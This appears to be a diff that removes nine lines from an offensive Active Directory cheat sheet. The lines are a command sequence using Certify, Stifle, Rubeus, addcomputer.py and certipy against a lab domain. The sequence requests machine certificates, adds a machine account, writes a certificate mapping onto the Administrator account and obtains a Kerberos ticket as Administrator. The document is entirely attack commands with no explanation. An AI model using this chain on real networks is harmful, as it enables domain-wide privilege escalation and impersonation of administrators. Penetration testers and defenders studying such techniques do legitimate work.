@@ -1,9 +1,0 @@
-Certify.exe request /ca:lab.lan\lab-dc01-ca /template:Machine /machine
-openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export | base64 -w 0
-Stifle.exe add /object:target /certificate:MIIMrQI... /password:P@ssw0rd
-Rubeus.exe asktgt /user:target /certificate:MIIMrQI... /password:P@ssw0rd
-addcomputer.py -method LDAPS -computer-name 'ESC13$' -computer-pass 'P@ssw0rd' -dc-host dc.lab.local 'lab.local/kuma'
-certipy req -target dc.lab.local -dc-ip 10.10.10.10 -u "ESC13$@lab.local" -p 'P@ssw0rd' -template Machine -ca LAB-CA
-Get-X509IssuerSerialNumberFormat -SerialNumber "<serial-number>" -IssuerDistinguishedName "<issuer-cn>"
-Add-AltSecIDMapping -DistinguishedName "CN=Administrator,CN=Users,DC=lab,DC=local" -MappingString "<output-x509-issuer-serial-number>"
-Rubeus.exe asktgt /user:Administrator /certificate:esc13.pfx /domain:lab.local /dc:dc.lab.local /show /nowrap
